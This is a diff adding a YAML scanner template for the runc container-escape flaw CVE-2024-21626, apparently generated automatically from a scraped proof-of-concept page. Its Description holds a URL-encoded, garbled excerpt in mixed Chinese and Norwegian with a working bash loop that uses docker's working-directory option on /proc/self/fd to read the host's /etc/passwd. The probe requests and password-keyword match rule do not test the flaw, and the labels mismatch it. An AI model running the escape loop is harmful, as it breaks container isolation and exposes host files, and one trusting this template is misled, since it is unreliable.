@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-6091'
+Name: 'runc 文件描述符泄漏漏洞（CVE-2024-21626）'
+CVEId: 'CVE-2024-21626'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/engine/install/ubuntu/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/cracking-containers-understanding-cve-2024-21626-in-runc/#gsc.tab=0'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】runc 文件描述符泄漏漏洞（CVE-2024-21626）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2024-21626%3C/h1%3E
+  %3Cp%3EPOC%3C/p%3E
+  %3Ch3%3E阿亨吉盖特%3C/h3%3E
+  %3Ch3%3Erunc 1.1.0 <= 1.1.11%3C/h3%3E
+  %3Ch3%3E安装和编辑工具%3C/h3%3E
+  %3Ch3%3E在 Ubuntu 20.04 中设置 VM 操作系统 ， 并将其与 docker 连接 ， 然后将其引导到操作系统中%3C/h3%3E
+  %3Cpre%3E%3Ccode%3Ehttps://docs.docker.com/engine/install/ubuntu/
+  %3C/code%3E%3C/pre%3E
+  %3Ch3%3EEndre patchet ' runc ' versjon i Docker直到sårbar ' runc ' versjon%3C/h3%3E
+  %3Cp%3ELast ned sårbar verjon（runc 1.1.11 og tidligere）fra github repo至runc：%3Cbr%3E
+  %3Ca href="https://github.com/opencontainers/runc/releases"%3Ehttps://github.com/opencontainers/runc/releases%3C/a%3E%3Cbr%3E
+  Valgte her runc.amd64 （avhet）%3Cbr%3E
+  %3Cimg src="https://github.com/KubernetesBachelor/CVE-2024-21626/assets/110845662/10ca92b4-a598-4e6a-9d55-092ee66528a9" alt="image"%3E%3C/p%3E
+  %3Ch3%3E自我利用%3C/h3%3E
+  %3Ch3%3E# K jørverify.sh脚 本%3C/h3%3E
+  %3Cpre%3E%3Ccode%3E### ! /bin/bash
+  for i in {4..20}; do
+   docker run -it --rm -w /proc/self/fd/$i ubuntu:20.04 bash -c "cat
+  /proc/self/cwd/../../../etc/passwd"
+  done
+  %3C/code%3E%3C/pre%3E
+  %3Cp%3E%3Cimg src="https://github.com/KubernetesBachelor/CVE-2024-21626/assets/110845662/d8c0844f-8b57-45e2-a12c-1e3830bfb426" alt="image"%3E%3C/p%3E
+  %3Ch3%3EEndre工作目录i Docke
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-11313）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111313
+  https://github.com/KubernetesBachelor/CVE-2024-21626
+  https://github.com/opencontainers/runc/releases
+  https://github.com/opencontainers/runc/releases%3C/a%3E%3Cbr%3E
+  https://github.com/KubernetesBachelor/CVE-2024-21626/assets/110845662/10ca92b4-a598-4e6a-9d55-092ee66528a9
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: runc 文件描述符泄漏漏洞（CVE-2024-21626）
+    Description: |
+      【语料描述】runc 文件描述符泄漏漏洞（CVE-2024-21626）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2024-21626%3C/h1%3E
+      %3Cp%3EPOC%3C/p%3E
+      %3Ch3%3E阿亨吉盖特%3C/h3%3E
+      %3Ch3%3Erunc 1.1.0 <= 1.1.11%3C/h3%3E
+      %3Ch3%3E安装和编辑工具%3C/h3%3E
+      %3Ch3%3E在 Ubuntu 20.04 中设置 VM 操作系统 ， 并将其与 docker 连接 ， 然后将其引导到操作系统中%3C/h3%3E
+      %3Cpre%3E%3Ccode%3Ehttps://docs.docker.com/engine/install/ubuntu/
+      %3C/code%3E%3C/pre%3E
+      %3Ch3%3EEndre patchet ' runc ' versjon i Docker直到sårbar ' runc ' versjon%3C/h3%3E
+      %3Cp%3ELast ned sårbar verjon（runc 1.1.11 og tidligere）fra github repo至runc：%3Cbr%3E
+      %3Ca href="https://github.com/opencontainers/runc/releases"%3Ehttps://github.com/opencontainers/runc/releases%3C/a%3E%3Cbr%3E
+      Valgte her runc.amd64 （avhet）%3Cbr%3E
+      %3Cimg src="https://github.com/KubernetesBachelor/CVE-2024-21626/assets/110845662/10ca92b4-a598-4e6a-9d55-092ee66528a9" alt="image"%3E%3C/p%3E
+      %3Ch3%3E自我利用%3C/h3%3E
+      %3Ch3%3E# K jørverify.sh脚 本%3C/h3%3E
+      %3Cpre%3E%3Ccode%3E### ! /bin/bash
+      for i in {4..20}; do
+       docker run -it --rm -w /proc/self/fd/$i ubuntu:20.04 bash -c "cat
+      /proc/self/cwd/../../../etc/passwd"
+      done
+      %3C/code%3E%3C/pre%3E
+      %3Cp%3E%3Cimg src="https://github.com/KubernetesBachelor/CVE-2024-21626/assets/110845662/d8c0844f-8b57-45e2-a12c-1e3830bfb426" alt="image"%3E%3C/p%3E
+      %3Ch3%3EEndre工作目录i Docke
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-11313）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-11313)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-11313). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
